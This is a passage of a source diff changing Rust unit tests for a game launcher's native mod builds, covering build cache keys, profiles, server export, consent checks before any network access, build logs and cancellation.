-        let bundle = bundle(&d, None).unwrap();
-        let key = || {
-            version_for(
-                A,
-                B,
-                Profile::Performance,
-                Target::Client,
-                std::slice::from_ref(&bundle),
-            )
-            .unwrap()
-        };
-        let first = key();
-        let hash = mod_hash(&bundle).unwrap();
-        let digest = source_digest(&bundle);
-        fs::write(d.join("engine/target/debug/output"), "two").unwrap();
-        assert_eq!(first, key());
-        assert_eq!(hash, mod_hash(&bundle).unwrap());
-        assert_eq!(digest, source_digest(&bundle));
-        let dest = dir("api-target-copy");
-        copy_bundle(&bundle, &dest).unwrap();
-        assert!(!dest.join("engine/target").exists());
-        assert!(dest.join("engine/empty").is_dir());
-        assert!(dest.join("other/target/keep").is_file());
-        fs::write(d.join("engine/Cargo.toml"), "changed").unwrap();
-        assert_ne!(first, key());
-    }
-
-    /// The test bundle (`tests/fixtures/native-crate-demo`): its crate's sources and data, and its
-    /// own data folder, are all in the build's key.
     #[test]
     fn the_key_covers_a_bundles_crate_and_data_files() {
-        let fixture =
-            Path::new(env!("CARGO_MANIFEST_DIR")).join("tests/fixtures/native-crate-demo");
         let d = dir("crate-key");
-        backend::copy_dir(&fixture, &d).unwrap();
-        let found = bundles(&d).unwrap();
-        assert_eq!(found[0].id, "crate_demo");
+        write_bundle(&d, "crate_demo", "fn hook() {}\n");
+        fs::write(d.join("src/salt.rs"), "pub const SALT: u32 = 42;\n").unwrap();
+        fs::create_dir_all(d.join("data/crate_demo")).unwrap();
+        fs::write(d.join("data/crate_demo/greeting.txt"), "hello").unwrap();
+        fs::write(d.join("Cargo.lock"), format!("version=4\n[[package]]\nname='itoa'\nversion='0.4.8'\nsource='registry+https://github.com/rust-lang/crates.io-index'\nchecksum='{}'\n", "a".repeat(64))).unwrap();
         let key = || {
             version_for(
                 A,
                 B,
-                Profile::Performance,
+                Profile::Optimized,
                 Target::Client,
+                None,
                 &bundles(&d).unwrap(),
             )
             .unwrap()
         };
         let mut seen = vec![key()];
+        // This package's pre-source-only build must not be reused with its staged data.
+        assert_ne!(seen[0], "native-aaaaaaa-2596136aef15");
         for file in [
-            "engine/src/lib.rs",
-            "engine/data/salt.txt",
-            "engine/Cargo.toml",
-            "data/greeting.txt",
+            "src/lib.rs",
+            "src/salt.rs",
+            "Cargo.toml",
+            "Cargo.lock",
+            "data/crate_demo/greeting.txt",
         ] {
             let mut bytes = fs::read(d.join(file)).unwrap();
-            bytes.extend_from_slice(b"\n");
+            if file == "Cargo.lock" {
+                bytes = String::from_utf8(bytes)
+                    .unwrap()
+                    .replace(&"a".repeat(64), &"b".repeat(64))
+                    .into_bytes();
+            } else {
+                bytes.extend_from_slice(b"\n");
+            }
             fs::write(d.join(file), bytes).unwrap();
             let now = key();
             assert!(!seen.contains(&now), "{file} is in the key");
@@ -3201,88 +4775,58 @@ mod tests {
     }
 
     #[test]
-    fn each_profile_has_its_own_key_and_performance_shares_its_folder_with_dev() {
-        let d = dir("profile-key");
-        write_bundle(&d, "hello", "fn hook() {}");
-        let found = bundles(&d).unwrap();
-        let keys: std::collections::BTreeSet<_> = (Profile::ALL.into_iter())
-            .map(|p| version_for(A, B, p, Target::Client, &found).unwrap())
-            .collect();
-        assert_eq!(keys.len(), 3);
-        // The last build in `native/target/fast/` is either's, as `fast`'s was before `dev`.
-        assert_eq!(record_key(Target::Client, Profile::Performance), "fast");
-        assert_eq!(record_key(Target::Client, Profile::Dev), "fast");
+    fn cached_mixin_output_isolated_from_next_build() {
+        let d = dir("injection-cache-stage");
+        let fresh = d.join("fresh");
+        let snapshot = d.join("snapshot");
+        let stage = d.join("stage");
+        let patched = Path::new("crates/horizon-client/src/game.rs");
+        fs::create_dir_all(fresh.join(patched).parent().unwrap()).unwrap();
+        fs::write(fresh.join(patched), "patched by mixins").unwrap();
+        sync(&fresh, &snapshot).unwrap();
+        sync(&snapshot, &stage).unwrap();
         assert_eq!(
-            record_key(Target::Server, Profile::Release),
-            "server-release"
+            fs::read_to_string(stage.join(patched)).unwrap(),
+            "patched by mixins"
         );
+
+        // A later no-mixin build stages the clean source and removes stale cached files.
+        let source = d.join("source");
+        fs::create_dir_all(source.join(patched).parent().unwrap()).unwrap();
+        fs::write(source.join(patched), "clean source").unwrap();
+        fs::write(stage.join("stale.rs"), "stale").unwrap();
+        sync(&source, &stage).unwrap();
+        assert_eq!(
+            fs::read_to_string(stage.join(patched)).unwrap(),
+            "clean source"
+        );
+        assert!(!stage.join("stale.rs").exists());
+        fs::remove_dir_all(d).unwrap();
     }
 
-    /// The server build (docs/server.md): compiled headless off the same source, with its own
-    /// key, and the game build's flags unchanged.
     #[test]
-    fn a_server_build_compiles_headless_with_its_own_key() {
-        let d = dir("server-key");
-        write_bundle(&d, "hello", "fn hook() {}");
-        let found = bundles(&d).unwrap();
-        let key = |target: Target| version_for(A, B, Profile::Performance, target, &found).unwrap();
-        assert_ne!(
-            key(Target::Client),
-            key(Target::Server),
-            "the two targets never stand in for each other"
-        );
-        assert_eq!(key(Target::Server), key(Target::Server));
-        assert_ne!(
-            key(Target::Server),
-            version_for(A, B, Profile::Release, Target::Server, &found).unwrap(),
-            "the profile is still in the server key"
-        );
-        let rust = Toolchain {
-            dir: PathBuf::from("/rust/1.99.1-x"),
-        };
-        let flags = |stage: &Path, target: Target| {
-            compile(
-                &rust,
-                stage,
-                target,
-                Path::new("/native/target"),
-                Profile::Performance,
-                "horizon-client",
-            )
-            .get_args()
-            .map(|a| a.to_string_lossy().into_owned())
-            .collect::<Vec<String>>()
-        };
-        let server = flags(&d, Target::Server);
-        assert!(server.contains(&"--no-default-features".into()));
-        assert!(
-            !server.iter().any(|a| a.starts_with("--features")),
-            "no feature the source doesn't have"
-        );
-        let client = flags(&d, Target::Client);
-        assert!(!client.contains(&"--no-default-features".into()));
-        // A source with the `mods` feature keeps it in both builds.
-        fs::create_dir_all(d.join("crates/horizon-client")).unwrap();
-        fs::write(
-            d.join("crates/horizon-client/Cargo.toml"),
-            "[features]\nmods = []\n",
+    fn a_native_build_without_a_record_is_refused_before_preparation() {
+        let _guard = scratch_state();
+        let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let Err(error) = pipeline(
+            &lease,
+            "native-missing-record-test",
+            Path::new("missing-mod-folder"),
+            Profile::Optimized,
+            Target::Client,
+            BuildOptions::default(),
+            &|_| panic!("invalid records must not start a build"),
         )
-        .unwrap();
-        for target in [Target::Client, Target::Server] {
-            let args = flags(&d, target);
-            assert!(
-                args.windows(2)
-                    .any(|w| w == ["--features", FEATURES].map(String::from)),
-                "{:?}: the mods feature stays on",
-                target
-            );
-        }
+        .map_err(String::from) else {
+            panic!("invalid build must be refused");
+        };
+        assert!(error.contains("native-mods.json record"), "{error}");
+        assert!(error.contains("Rebuild it"), "{error}");
     }
 
-    /// A record (`native-mods.json`) says what it compiles; one from before targets were
-    /// recorded is a client build, so it still reads ([`about`]).
+    /// A record (`native-mods.json`) must name its target ([`about`]).
     #[test]
-    fn a_builds_record_names_its_target_and_older_ones_still_read() {
+    fn a_builds_record_requires_a_valid_target() {
         let d = dir("about-target");
         let record = |target: Option<&str>| {
             let json = match target {
@@ -3292,21 +4836,17 @@ mod tests {
                 None => format!(r#"{{"base":"v2026.10.13","horizon":"{A}"}}"#),
             };
             fs::write(d.join("native-mods.json"), json).unwrap();
-            about_in(&d).unwrap()
+            about_in(&d)
         };
-        assert_eq!(
-            record(None).target,
-            Target::Client,
-            "a build from before targets"
-        );
-        assert_eq!(record(Some("client")).target, Target::Client);
-        assert_eq!(record(Some("server")).target, Target::Server);
-        assert_eq!(record(Some("anything-else")).target, Target::Client);
-        assert_eq!(record(None).horizon, A);
+        assert_eq!(record(None), None);
+        assert_eq!(record(Some("client")).unwrap().target, Target::Client);
+        assert_eq!(record(Some("server")).unwrap().target, Target::Server);
+        assert_eq!(record(Some("anything-else")), None);
+        assert_eq!(record(Some("client")).unwrap().horizon, A);
     }
 
-    /// The export ([`build_server`]): a standalone runtime folder with the engine, the mods'
-    /// data and the build's record, engine still executable, and nothing of the player's
+    /// The export ([`build_server`]): a standalone runtime folder with the engine, resources
+    /// and the build's record, engine still executable, and nothing of the player's
     /// overwritten.
     #[test]
     fn an_exported_server_folder_keeps_its_files_and_overwrites_nothing() {
@@ -3321,8 +4861,8 @@ mod tests {
             )
             .unwrap();
         }
-        fs::create_dir_all(built.join("native-data/bake")).unwrap();
-        fs::write(built.join("native-data/bake/table.bin"), b"data").unwrap();
+        fs::create_dir_all(built.join("resources/data/bake")).unwrap();
+        fs::write(built.join("resources/data/bake/table.json"), b"{}").unwrap();
         fs::create_dir_all(built.join("resources")).unwrap();
         fs::write(built.join("resources/lang.json"), b"{}").unwrap();
         let out = dir("export-out");
@@ -3333,8 +4873,8 @@ mod tests {
             b"engine"
         );
         assert_eq!(
-            fs::read(output.join("native-data/bake/table.bin")).unwrap(),
-            b"data"
+            fs::read(output.join("resources/data/bake/table.json")).unwrap(),
+            b"{}"
         );
         assert_eq!(fs::read(output.join("resources/lang.json")).unwrap(), b"{}");
         assert_eq!(
@@ -3365,6 +4905,121 @@ mod tests {
 
     #[test]
     fn server_install_is_not_playable_and_export_survives_cache_removal() {
+        if std::env::var_os("HORIZON_SERVER_EXPORT_TEST_CHILD").as_deref()
+            != Some(std::ffi::OsStr::new("1"))
+        {
+            // Environment overrides belong to this exact-test process only;
+            // unrelated libtest threads must never see a temporary cache root.
+            let home = tempfile::tempdir().unwrap();
+            let temporary = home.path().join("tmp");
+            fs::create_dir(&temporary).unwrap();
+            let mut command = Command::new(std::env::current_exe().unwrap());
+            command
+                .args([
+                    "--include-ignored",
+                    "--exact",
+                    "native_mods::tests::server_install_is_not_playable_and_export_survives_cache_removal",
+                    "--nocapture",
+                ])
+                .env("HORIZON_SERVER_EXPORT_TEST_CHILD", "1")
+                .env("HORIZON_LAUNCHER_NO_SELF_UPDATE", "1")
+                .env("HORIZON_NO_AUDIO", "1")
+                .env("RUST_BACKTRACE", "0")
+                .env("TMPDIR", &temporary)
+                .env("TMP", &temporary)
+                .env("TEMP", &temporary)
+                .stdin(Stdio::null())
+                .stdout(Stdio::piped())
+                .stderr(Stdio::piped());
+            for (variable, directory) in [
+                ("HORIZON_LAUNCHER_HOME", "launcher"),
+                ("HORIZON_HOME", "home"),
+                ("XDG_DATA_HOME", "data"),
+                ("XDG_CONFIG_HOME", "config"),
+                ("XDG_CACHE_HOME", "cache"),
+                ("HORIZON_LAUNCHER_TRASH", "trash"),
+                ("HORIZON_LAUNCHER_CLIPBOARD", "clipboard"),
+                ("HORIZON_LAUNCHER_DESKTOP", "desktop"),
+            ] {
+                command.env(variable, home.path().join(directory));
+            }
+            // wait_with_output consumes the child, waits and closes its pipes
+            // before any removal of the private home. Never replay raw stderr.
+            let output = command
+                .spawn()
+                .expect("operation=spawn path_class=test_binary")
+                .wait_with_output()
+                .expect("operation=wait path_class=test_binary");
+            let stderr = String::from_utf8_lossy(&output.stderr);
+            let step = stderr
+                .lines()
+                .filter_map(|line| line.strip_prefix("NATIVE_SERVER_EXPORT_STEP="))
+                .rfind(|step| {
+                    [
+                        "prepare_base",
+                        "prepare_package",
+                        "install",
+                        "discoverability",
+                        "export",
+                        "remove_cache",
+                        "verify_export",
+                        "remove_project",
+                        "verify_package",
+                        "load_runtime",
+                        "verify_runtime",
+                        "cleanup",
+                    ]
+                    .contains(step)
+                })
+                .unwrap_or("not_started");
+            let diagnostic = [
+                ("install", "NATIVE_SERVER_EXPORT_INSTALL_OS="),
+                ("remove", "NATIVE_SERVER_EXPORT_REMOVE_OS="),
+            ]
+            .into_iter()
+            .find_map(|(operation, prefix)| {
+                stderr.lines().find_map(|line| {
+                    line.strip_prefix(prefix)?
+                        .parse::<i32>()
+                        .ok()
+                        .map(|code| (operation, code))
+                })
+            })
+            .unwrap_or(("isolated_test", 0));
+            let assertion = stderr.lines().any(|line| {
+                line.starts_with("assertion failed:") || line.starts_with("assertion `")
+            });
+            let error_class = match diagnostic.0 {
+                "install" => "install_error",
+                "remove" => "remove_error",
+                _ if assertion => "assertion",
+                _ => "other",
+            };
+            let completion = b"NATIVE_SERVER_EXPORT_COMPLETE";
+            let completed = output
+                .stdout
+                .windows(completion.len())
+                .filter(|window| *window == completion)
+                .count()
+                == 1;
+            let status = output.status;
+            assert!(
+                status.success() && completed,
+                "step={step} exit_status={status} completed={completed} error_class={error_class} operation={} path_class=server_cache os_error={}",
+                diagnostic.0,
+                diagnostic.1
+            );
+            drop(stderr);
+            drop(output);
+            home.close().unwrap_or_else(|error| {
+                panic!(
+                    "step=remove_private_home exit_status={status} error_class=remove_error operation=remove path_class=private_home os_error={:?}",
+                    error.raw_os_error()
+                )
+            });
+            return;
+        }
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=prepare_base");
         let base = "native-test-server-base";
         let version = "native-test-server-cache";
         let source = backend::version_dir(base);
@@ -3375,37 +5030,103 @@ mod tests {
         )
         .unwrap();
         fs::write(source.join(Target::Server.binary()), b"unmodded").unwrap();
+        let native_dir = horizon_platform::mod_package::mod_list::NATIVE_DIR;
+        fs::create_dir_all(source.join(native_dir).join("stale")).unwrap();
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=prepare_package");
+        let project = dir("server-runtime-project");
+        write_bundle(&project, "exported", "pub fn hook() {}");
+        for (path, bytes) in [
+            ("assets/exported/probe.txt", "asset"),
+            ("data/exported/native/probe.json", "{}"),
+            ("jars/cache.jar", "not a project file"),
+        ] {
+            let path = project.join(path);
+            fs::create_dir_all(path.parent().unwrap()).unwrap();
+            fs::write(path, bytes).unwrap();
+        }
+        let bundle = bundle_in(&project).unwrap().unwrap();
         let binary = dir("server-install").join("built");
         fs::write(&binary, b"modded").unwrap();
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=install");
         install(
             base,
             version,
             Target::Server,
             &binary,
+            &[],
             &serde_json::json!({"target":"server"}),
-            |d| {
-                fs::create_dir_all(d.join("native-data")).unwrap();
-                fs::write(d.join("native-data/test"), b"baked").unwrap();
-                Ok(())
-            },
+            &[bundle],
         )
-        .unwrap();
+        .unwrap_or_else(|error| {
+            // install's public error is a String. Recover only the numeric std
+            // I/O suffix, never its arbitrary message or filesystem paths.
+            let code = error
+                .rsplit_once("(os error ")
+                .and_then(|(_, tail)| tail.strip_suffix(')'))
+                .and_then(|number| number.parse::<i32>().ok())
+                .unwrap_or(0);
+            panic!("NATIVE_SERVER_EXPORT_INSTALL_OS={code}")
+        });
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=discoverability");
         assert!(!backend::installed().contains(&version.to_string()));
         let cached = Target::Server.directory(version);
         let output = dir("server-independent").join("export");
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=export");
         export(&cached, &output).unwrap();
-        fs::remove_dir_all(cached).unwrap();
+        // install/export retain no files, iterators or compiler/tool children;
+        // their synchronous calls have returned before this cache deletion.
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=remove_cache");
+        fs::remove_dir_all(cached).unwrap_or_else(|error| {
+            panic!(
+                "NATIVE_SERVER_EXPORT_REMOVE_OS={}",
+                error.raw_os_error().unwrap_or(0)
+            )
+        });
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=verify_export");
         assert_eq!(
             fs::read(output.join(Target::Server.binary())).unwrap(),
             b"modded"
         );
-        assert_eq!(fs::read(output.join("native-data/test")).unwrap(), b"baked");
         assert_eq!(
             fs::read(output.join(".local/horizon-client/26.3/facts.json")).unwrap(),
             b"facts"
         );
         assert!(output.join("native-mods.json").is_file());
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=remove_project");
+        fs::remove_dir_all(project).unwrap_or_else(|error| {
+            panic!(
+                "NATIVE_SERVER_EXPORT_REMOVE_OS={}",
+                error.raw_os_error().unwrap_or(0)
+            )
+        });
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=verify_package");
+        let package = output.join(native_dir).join("exported");
+        assert_eq!(
+            fs::read(package.join("assets/exported/probe.txt")).unwrap(),
+            b"asset"
+        );
+        assert_eq!(
+            fs::read(package.join("data/exported/native/probe.json")).unwrap(),
+            b"{}"
+        );
+        assert!(!package.join("jars").exists());
+        assert!(!output.join(native_dir).join("stale").exists());
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=load_runtime");
+        let runtime = horizon_platform::mod_package::runtime::Runtime::load(
+            &output.join(Target::Server.binary()),
+            &[mod_vocab::__private::native::BuiltMod {
+                id: "exported",
+                version: "0.1.0",
+                side: mod_vocab::Side::Client,
+            }],
+        )
+        .unwrap();
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=verify_runtime");
+        assert_eq!(runtime.packages()[0].path, package);
+        eprintln!("NATIVE_SERVER_EXPORT_STEP=cleanup");
+        drop(runtime);
         let _ = fs::remove_dir_all(source);
+        println!("NATIVE_SERVER_EXPORT_COMPLETE");
     }
 
     /// The export's own gate: an output that already exists is refused before anything is
@@ -3413,7 +5134,8 @@ mod tests {
     /// and no instance is edited or version selected.
     #[test]
     fn a_server_build_refuses_an_existing_output_before_building() {
-        let _guard = LOG_TEST.lock().unwrap();
+        let _guard = scratch_state();
+        backend::Settings::load().allow_native_mods().unwrap();
         let output = dir("server-output");
         let folder = dir("server-mods");
         write_bundle(&folder, "hello", "fn hook() {}");
@@ -3423,11 +5145,13 @@ mod tests {
             "v0.0.0-not-installed",
             &folder,
             &output,
-            true,
-            Profile::Performance,
+            Some(Profile::Optimized),
+            false,
             |_| {},
+            |_| false,
         )
         .unwrap_err();
+        let err = String::from(err);
         assert!(err.contains("already exists"), "{err}");
         assert!(fs::read_to_string(log_path()).unwrap().contains(&err));
         let managed = root().join("forbidden-export");
@@ -3435,11 +5159,13 @@ mod tests {
             "v0.0.0-not-installed",
             &folder,
             &managed,
-            true,
-            Profile::Performance,
+            Some(Profile::Optimized),
+            false,
             |_| {},
+            |_| false,
         )
         .unwrap_err();
+        let err = String::from(err);
         assert!(
             err.contains("outside the launcher's managed folders"),
             "{err}"
@@ -3454,19 +5180,139 @@ mod tests {
     }
 
     #[test]
-    fn the_setting_picks_the_profile_and_the_old_switch_still_picks_release() {
-        let mut settings = crate::backend::Settings::default();
-        assert_eq!(Profile::chosen(&settings), Profile::Performance);
-        settings.native_release = true;
-        assert_eq!(Profile::chosen(&settings), Profile::Release);
-        settings.native_profile = Some(Profile::Dev);
-        assert_eq!(Profile::chosen(&settings), Profile::Dev);
-        assert_eq!(Profile::parse("performance"), Some(Profile::Performance));
-        assert_eq!(Profile::parse("fast"), Some(Profile::Performance));
-        assert_eq!(Profile::parse(" release "), Some(Profile::Release));
-        assert_eq!(Profile::parse("debug"), None);
-        let text = serde_json::to_string(&settings).unwrap();
-        assert!(text.contains("\"native_profile\":\"dev\""), "{text}");
+    fn automatic_build_does_not_save_its_effective_profile() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let file = backend::data_dir().join("instances.json");
+        let previous = fs::read(&file).ok();
+        let stored = br#"{"instances":{"horizon":{"native_profile":"balanced"}}}"#;
+        fs::write(&file, stored).unwrap();
+        let instance = instances::find("horizon").unwrap();
+        let folder = dir("automatic-profile");
+        let error = build(
+            "v2099.09.09",
+            &folder,
+            &instance,
+            None,
+            Asked {
+                caller: Caller::CommandLine,
+                back_up: false,
+            },
+            |_| {},
+            |_| false,
+        )
+        .unwrap_err();
+        assert!(String::from(error).contains("is not prepared yet"));
+        assert_eq!(fs::read(&file).unwrap(), stored);
+        if let Some(previous) = previous {
+            fs::write(file, previous).unwrap();
+        } else {
+            fs::remove_file(file).unwrap();
+        }
+        fs::remove_dir_all(folder).unwrap();
+        original.save().unwrap();
+    }
+
+    #[test]
+    fn folder_planning_reuses_the_build_snapshot_without_restaging_packages() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let folder = dir("profile-snapshot");
+        write_bundle(&folder, "snapshot", "");
+        fs::write(
+            folder.join("Cargo.toml"),
+            "[package]\nname='snapshot'\nversion='0.1.0'\n[dependencies]\nhorizon-client='0.1'\n",
+        )
+        .unwrap();
+        let preview = root().join(planning::CHECKED);
+        fs::create_dir_all(&preview).unwrap();
+        let sentinel = preview.join("snapshot-sentinel");
+        fs::write(&sentinel, b"retained").unwrap();
+        let plan = planning::classify(&folder, None).unwrap();
+        assert_eq!(plan.mods.len(), 1);
+        assert_eq!(plan.mods[0].0, "snapshot");
+        assert!(
+            matches!(&plan.mods[0].1, Route::Invalid { reason } if reason.contains("E_GAME_DEPENDENCY"))
+        );
+        assert_eq!(fs::read(&sentinel).unwrap(), b"retained");
+        fs::remove_file(sentinel).unwrap();
+        fs::remove_dir_all(folder).unwrap();
+        original.save().unwrap();
+    }
+
+    #[test]
+    fn missing_consent_blocks_all_build_routes_before_http_or_staging() {
+        use std::net::TcpListener;
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        let listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        listener.set_nonblocking(true).unwrap();
+        fs::create_dir_all(backend::data_dir()).unwrap();
+        fs::write(backend::data_dir().join("settings.json"), serde_json::json!({"native_warning": true, "proxy": format!("http://{}", listener.local_addr().unwrap())}).to_string()).unwrap();
+        let folder = dir("consent-missing");
+        let output = folder.join("export");
+        let log_before = fs::read(log_path()).ok();
+        fn denied<T>(result: Result<T, Failed>) {
+            assert!(matches!(result, Err(Failed::NoConsent)));
+        }
+        let profile = Profile::Optimized;
+        let base = "uninstalled";
+        denied(build_server(
+            base,
+            &folder,
+            &output,
+            Some(profile),
+            false,
+            |_| {},
+            |_| false,
+        ));
+        for choice in [Some(profile), None] {
+            denied(build(
+                base,
+                &folder,
+                &instances::selected(),
+                choice,
+                Asked {
+                    caller: Caller::CommandLine,
+                    back_up: false,
+                },
+                |_| {},
+                |_| false,
+            ));
+        }
+        denied(sync_internals(&folder));
+        let expected = require_consent().unwrap_err().to_string();
+        assert_eq!(
+            pinned_catalog_with_modules(&folder).err().unwrap(),
+            expected
+        );
+        let preview = root().join(planning::CHECKED);
+        fs::create_dir_all(&preview).unwrap();
+        let marker = preview.join("permission-sentinel");
+        fs::write(&marker, b"unchanged").unwrap();
+        denied(routes(&folder, None));
+        assert_eq!(
+            fs::read(&marker).unwrap(),
+            b"unchanged",
+            "preview never stages before consent"
+        );
+        fs::remove_file(marker).unwrap();
+        assert!(
+            matches!(listener.accept(), Err(error) if error.kind() == std::io::ErrorKind::WouldBlock),
+            "zero HTTP requests"
+        );
+        assert!(!output.exists());
+        assert_eq!(
+            fs::read(log_path()).ok(),
+            log_before,
+            "no build staging or log writes"
+        );
+        backend::Settings::load().allow_native_mods().unwrap();
+        assert!(backend::Settings::load().native_mods_allowed_at.is_some());
+        require_consent().unwrap();
+        original.save().unwrap();
     }
 
     /// The build log ([`clear_log`], [`append_log`]): fresh for every attempt, and an early
@@ -3474,7 +5320,8 @@ mod tests {
     /// one log file.
     #[test]
     fn the_log_is_fresh_per_attempt_and_keeps_early_failures() {
-        let _guard = LOG_TEST.lock().unwrap();
+        let _guard = scratch_state();
+        backend::Settings::load().allow_native_mods().unwrap();
         clear_log().unwrap();
         append_log("the last build's output").unwrap();
         clear_log().unwrap();
@@ -3490,110 +5337,647 @@ mod tests {
             "v0.0.0-not-installed",
             &folder,
             &out.join("server"),
-            true,
-            Profile::Performance,
+            Some(Profile::Optimized),
+            false,
             |_| {},
+            |_| false,
         )
         .unwrap_err();
+        let err = String::from(err);
         assert!(err.contains("is not prepared yet"), "{err}");
         let log = fs::read_to_string(log_path()).unwrap();
         assert!(log.contains("is not prepared yet"), "{log}");
+        // The command line's log names the command that prepares it (#18659).
+        assert!(log.contains("`horizon-launcher prepare --version"), "{log}");
+        assert!(!log.contains("Build again"), "{log}");
         assert!(!log.contains("the last build's output"), "{log}");
         // A failure after compiler output keeps those diagnostics and the final reason.
-        let failure: Result<(), String> = logged(|| {
+        let failure: Result<(), String> = logged(String::clone, &|_| {}, |_| {
             append_log("error[E0425]: cannot find value `missing` in this scope")?;
             Err("Could not export the engine".into())
         });
         assert!(failure.is_err());
         let log = fs::read_to_string(log_path()).unwrap();
         assert!(log.starts_with("error[E0425]"), "{log}");
-        assert!(
-            log.ends_with("The build failed: Could not export the engine\n"),
-            "{log}"
-        );
+        assert_result_then_cleanup(&log, "The build failed: Could not export the engine");
         assert!(!log.contains("Build completed."), "{log}");
-        let success: Result<(), String> = logged(|| Ok(()));
+        let success: Result<(), String> = logged(String::clone, &|_| {}, |_| Ok(()));
         success.unwrap();
+        let log = fs::read_to_string(log_path()).unwrap();
+        assert_result_then_cleanup(&log, "Build completed.");
+        assert!(!log.contains("error[E0425]"), "{log}");
+        assert!(!log.contains("The build failed:"), "{log}");
+    }
+
+    /// #18469: a build attempt from the window while another build or its cleanup holds the
+    /// lease leaves that build's log, result included, as it is.
+    #[test]
+    fn a_busy_attempt_leaves_the_running_builds_log_alone() {
+        let _guard = scratch_state();
+        clear_log().unwrap();
+        append_log("Build completed.").unwrap();
+        let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        assert_eq!(begin_log(), Ok(false));
         assert_eq!(
             fs::read_to_string(log_path()).unwrap(),
             "Build completed.\n"
         );
+        drop(lease);
+        assert_eq!(begin_log(), Ok(true));
+        assert_eq!(fs::read(log_path()).unwrap(), b"");
     }
 
-    fn record(horizon: &str, mods: &[(&str, &str)]) -> Record {
-        Record {
-            horizon: horizon.into(),
-            mixins: "m1".into(),
-            mods: mods
-                .iter()
-                .map(|(a, b)| (a.to_string(), b.to_string()))
-                .collect(),
+    /// #18669: the window gets the result while the build still holds its lease, and only then
+    /// does the old-build cleanup run; what the caller gets back waits for the cleanup.
+    #[test]
+    fn the_result_is_handed_on_before_the_cleanup() {
+        let _guard = scratch_state();
+        for outcome in [Ok(7), Err("Could not export the engine".to_string())] {
+            let order = std::cell::RefCell::new(Vec::new());
+            let returned = logged_then(
+                String::clone,
+                crate::native_cache::Cache::acquire(&backend::build_dir()).map_err(cache_error),
+                |_| outcome.clone(),
+                |result| {
+                    order.borrow_mut().push("result");
+                    // The lease is still held: a new attempt is refused as busy.
+                    assert_eq!(begin_log(), Ok(false));
+                    result
+                },
+                |_| order.borrow_mut().push("cleanup"),
+            );
+            assert_eq!(returned, outcome);
+            assert_eq!(*order.borrow(), ["result", "cleanup"]);
+            let log = fs::read_to_string(log_path()).unwrap();
+            let line = match &outcome {
+                Ok(_) => "Build completed.".to_string(),
+                Err(error) => format!("The build failed: {error}"),
+            };
+            assert_eq!(log.lines().last(), Some(line.as_str()), "{log}");
         }
     }
 
+    /// #18669: a build started while this launcher's last build still cleans up says so and
+    /// waits, rather than being refused as busy; Stop ends the wait.
     #[test]
-    fn a_build_is_up_to_date_incremental_or_the_first() {
-        let now = record("aaaaaaa1111", &[("zoom", "1"), ("keys", "1")]);
-        assert_eq!(classify(true, None, &now), Plan::UpToDate);
-        assert_eq!(classify(false, None, &now), Plan::First);
-        assert_eq!(
-            First_label(),
-            "First build: the whole game (several minutes)"
+    fn a_build_waits_for_the_last_cleanup_and_stop_ends_the_wait() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        let cleaning = BUILD_TURN
+            .lock()
+            .unwrap_or_else(std::sync::PoisonError::into_inner);
+        let steps = std::cell::RefCell::new(Vec::new());
+        let result = build_then(
+            "v0.0.0-not-installed",
+            || Ok(dir("waits")),
+            false,
+            &instances::selected(),
+            None,
+            Asked {
+                caller: Caller::Window,
+                back_up: false,
+            },
+            |step| {
+                if matches!(step, Step::Waiting) {
+                    cancel();
+                }
+                steps.borrow_mut().push(step.label());
+            },
+            |_| false,
+            |result| result,
         );
-        let before = record("aaaaaaa1111", &[("zoom", "1"), ("keys", "0")]);
-        assert_eq!(
-            classify(false, Some(&before), &now),
-            Plan::Incremental(vec!["mods keys".into()])
+        drop(cleaning);
+        CANCEL.store(false, Ordering::Relaxed);
+        original.save().unwrap();
+        assert!(
+            matches!(&result, Err(Failed::Other(error)) if error == CANCELLED),
+            "{:?}",
+            result.map_err(String::from)
         );
-        let mut next = record("bbbbbbb2222", &[("zoom", "2"), ("keys", "1")]);
-        let plan = classify(false, Some(&before), &next);
-        assert_eq!(
-            plan.label(),
-            "Incremental rebuild: Horizon commit aaaaaaa to bbbbbbb; mods keys, zoom"
+        assert_eq!(*steps.borrow(), [Step::Waiting.label()]);
+    }
+
+    /// #19300: a Stop pressed after the window started a build but before its worker ran ends
+    /// that build before any step, rather than being cleared by it.
+    #[test]
+    fn a_stop_pressed_before_the_worker_runs_ends_the_build() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        backend::Settings::load().allow_native_mods().unwrap();
+        arm_cancel();
+        cancel();
+        let steps = std::cell::RefCell::new(Vec::new());
+        let result = build_then(
+            "v0.0.0-not-installed",
+            || -> Result<PathBuf, String> { panic!("staged after Stop") },
+            false,
+            &instances::selected(),
+            None,
+            Asked {
+                caller: Caller::Window,
+                back_up: false,
+            },
+            |step| steps.borrow_mut().push(step.label()),
+            |_| false,
+            |result| result,
         );
-        // A removed mod counts as a change too.
-        next = record("aaaaaaa1111", &[("zoom", "1")]);
-        let plan = classify(false, Some(&now), &next);
-        assert_eq!(plan, Plan::Incremental(vec!["mods keys".into()]));
+        arm_cancel();
+        original.save().unwrap();
+        assert!(
+            matches!(&result, Err(Failed::Other(error)) if error == CANCELLED),
+            "{:?}",
+            result.map_err(String::from)
+        );
+        assert!(steps.borrow().is_empty(), "{:?}", steps.borrow());
+    }
+
+    /// #19300: an SDK index request that failed while Stop was pending ends as the stop.
+    #[test]
+    fn a_failed_index_request_while_stopping_ends_as_the_stop() {
+        let _guard = scratch_state();
